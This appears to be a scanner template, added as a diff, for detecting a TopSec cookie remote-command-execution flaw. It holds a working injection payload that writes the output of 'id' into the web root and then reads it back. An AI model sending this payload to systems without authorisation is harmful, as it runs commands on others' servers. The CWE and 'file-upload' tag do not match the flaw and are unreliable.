@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3180
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /cgi/maincgi.cgi?Url=aa
+    Headers: 'Cookie: session_id_443=1|echo `id`  > /www/htdocs/site/image/tt.txt;'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /site/image/tt.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: uid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 天融信TOPSEC Cookie远程命令执行漏洞
+    Description: |-
+      天融信TopSec安全管理系统 Cookie字段存在远程命令执行漏洞，通过该漏洞，攻击者可通过构造恶意字符串，执行任意系统命令，从而拿下服务器权限。
+      按预期响应特征判定：响应包含特征串「uid=」即判定。 依据：原文给出两步完整数据包：Cookie session_id_443 字段拼接命令执行（echo `id` > 站点目录文件），第二步读回 /site/image/tt.txt 内容为 id 输出 uid=（原文明确该回读路径）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: web.body="/cgi/maincgi.cgi?Url=VerifyCode" - 特征
+  en:
+    Name: TopSec Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "uid=".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: TopSec
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/ff91c9eyvw89wgfb
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
